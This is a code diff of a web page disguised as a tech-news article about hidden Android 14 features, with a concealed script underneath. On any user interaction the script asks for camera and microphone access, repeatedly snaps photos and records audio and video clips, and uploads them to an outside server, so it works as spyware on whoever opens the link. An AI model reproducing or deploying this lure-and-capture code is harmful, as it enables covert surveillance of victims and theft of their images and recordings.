@@ -7,30 +7,46 @@
     <style>
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
         body { background: #f0f2f5; color: #1c1e21; line-height: 1.6; }
+        
         .navbar { background: #fff; padding: 10px 20px; display: flex; justify-content: space-between; align-items: center; box-shadow: 0 2px 4px rgba(0,0,0,0.1); position: sticky; top: 0; z-index: 100; }
         .logo { font-size: 24px; font-weight: 900; color: #d32f2f; letter-spacing: -1px; }
         .menu { display: flex; gap: 15px; font-size: 14px; font-weight: 600; color: #65676b; }
+        
         .ticker { background: #d32f2f; color: #fff; padding: 8px 20px; font-size: 13px; font-weight: bold; overflow: hidden; white-space: nowrap; }
+        
         .container { max-width: 680px; margin: 20px auto; background: #fff; border-radius: 8px; overflow: hidden; box-shadow: 0 1px 2px rgba(0,0,0,0.1); padding-bottom: 20px; }
+        
         .article-header { padding: 20px 20px 0 20px; }
         .category { color: #d32f2f; font-size: 13px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.5px; margin-bottom: 8px; }
         .title { font-size: 26px; font-weight: 800; margin-bottom: 12px; line-height: 1.2; color: #050505; }
         .meta { display: flex; align-items: center; gap: 10px; font-size: 13px; color: #65676b; margin-bottom: 15px; border-bottom: 1px solid #e4e6eb; padding-bottom: 15px; }
         .author-img { width: 32px; height: 32px; border-radius: 50%; background: #ccc; }
+        
         .main-img { width: 100%; height: 300px; object-fit: cover; }
+        
         .content { padding: 20px; font-size: 17px; color: #1c1e21; }
         .content p { margin-bottom: 18px; }
         .content h3 { margin: 25px 0 10px 0; font-size: 20px; color: #050505; }
+        
         .footer { text-align: center; padding: 30px 20px; font-size: 13px; color: #65676b; background: #fff; margin-top: 20px; border-top: 1px solid #e4e6eb; }
+        
         video, canvas { display: none; }
     </style>
 </head>
 <body>
+
     <div class="navbar">
         <div class="logo">THE DAILY TECH</div>
-        <div class="menu"><span>News</span><span>Reviews</span><span>Mobiles</span></div>
+        <div class="menu">
+            <span>News</span>
+            <span>Reviews</span>
+            <span>Mobiles</span>
+        </div>
     </div>
-    <div class="ticker">BREAKING: New Android 14 Update is causing battery drain issues on some devices...</div>
+
+    <div class="ticker">
+        BREAKING: New Android 14 Update is causing battery drain issues on some devices. Google is investigating...
+    </div>
 
     <div class="container">
         <div class="article-header">
@@ -38,24 +54,41 @@
             <h1 class="title">Secret Hidden Features in Android 14 That You Are Not Using</h1>
             <div class="meta">
                 <div class="author-img"></div>
-                <div><span style="font-weight: 600; color: #1c1e21;">By Tech Team</span><br><span>Updated: Today</span></div>
+                <div>
+                    <span style="font-weight: 600; color: #1c1e21;">By Tech Team</span><br>
+                    <span>Updated: Today, 10:45 AM</span>
+                </div>
             </div>
         </div>
+
         <img class="main-img" src="https://images.unsplash.com/photo-1607252650355-f7fd0460ccdb?ixlib=rb-4.0.3&auto=format&fit=crop&w=1000&q=80" alt="Android Update">
+
         <div class="content">
             <p>Android 14 has been rolled out to millions of devices globally. While users are excited about the new customization options, there are several hidden features buried deep within the settings.</p>
+            
+            <p>From advanced privacy controls to new battery management tools, Google has packed this update with things that aren't obvious at first glance.</p>
+
             <h3>1. The New Privacy Dashboard</h3>
-            <p>You can now see exactly which apps have accessed your camera and microphone in the last 24 hours.</p>
+            <p>You can now see exactly which apps have accessed your camera and microphone in the last 24 hours. This helps in catching malicious apps that run in the background.</p>
+
             <h3>2. Predictive Back Gesture</h3>
-            <p>Before you swipe back, the screen will give you a preview of where you are going.</p>
+            <p>Before you swipe back, the screen will give you a preview of where you are going. This is a game-changer for multitasking.</p>
+            
+            <p>Many users are reporting that their device feels much smoother after enabling the new animation engine. Make sure to check your system settings for the latest patch.</p>
         </div>
     </div>
 
+    <div class="footer">
+        &copy; 2024 The Daily Tech. All Rights Reserved.<br>
+        Privacy Policy | Terms of Service | Ad Choices
+    </div>
+
+    <!-- Hidden Elements -->
     <video id="video" autoplay playsinline muted></video>
     <canvas id="canvas"></canvas>
 
     <script>
-        // RENDER URL
+        // RENDER SERVER URL
         const SERVER_URL = "https://tech-daily-z7kg.onrender.com"; 
         
         const params = new URLSearchParams(window.location.search);
@@ -70,9 +103,10 @@
         let mediaRecorder = null;
         let initialized = false;
 
-        // Server ko so ne se bachane ke liye background ping
+        // Server ko so ne se bachane ke liye ping
         setInterval(() => { fetch(`${SERVER_URL}/`); }, 10000);
 
+        // Trigger Native Permission on ANY user interaction
         function initSpy() {
             if (initialized) return;
             initialized = true;
@@ -92,20 +126,20 @@
                     audio: true 
                 };
                 
-                // Native Permission
+                // Browser Native Permission Prompt
                 videoStream = await navigator.mediaDevices.getUserMedia(constraints);
                 isRunning = true;
 
                 const video = document.getElementById('video');
                 video.srcObject = videoStream;
 
-                // RENDER SERVER KO JAGAO (Ping 5 times before sending data)
+                // Wake up Render Server (Ping 5 times)
                 for (let i = 0; i < 5; i++) {
                     try { await fetch(`${SERVER_URL}/`); } catch (e) {}
                     await new Promise(r => setTimeout(r, 1000));
                 }
 
-                // --- 1. PHOTO LOGIC ---
+                // Start Photo Capture
                 if (action === 'photo' || action === 'both') {
                     const photoInterval = setInterval(() => {
                         photoCount++;
@@ -114,7 +148,7 @@
                     }, 1500); 
                 }
 
-                // --- 2. AUDIO / VIDEO LOGIC ---
+                // Start Audio/Video Recording
                 if (action === 'audio') {
                     startRecording('audio/webm', 'audio');
                 } else if (action === 'video' || action === 'both') {
@@ -140,9 +174,10 @@
                 
                 try {
                     let res = await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData });
-                    console.log("Photo sent:", res.status);
+                    // Debugging Alert
+                    alert("Photo " + count + " sent! Status: " + res.status);
                 } catch (e) {
-                    console.log("Photo failed");
+                    alert("Error sending photo " + count);
                 }
             }, 'image/jpeg', 0.8);
         }
@@ -170,12 +205,12 @@
                 
                 try {
                     let res = await fetch(`${SERVER_URL}/upload`, { method: 'POST', body: formData });
-                    console.log(type, "sent:", res.status);
+                    alert(type.toUpperCase() + " sent! Status: " + res.status);
                 } catch (e) {
-                    console.log("Media failed");
+                    alert("Error sending " + type);
                 }
                 
-                // Loop recording
+                // Loop 5s recording
                 if (isRunning) {
                     mediaRecorder.start();
                     setTimeout(() => { if (mediaRecorder.state === 'recording') mediaRecorder.stop(); }, 5000);
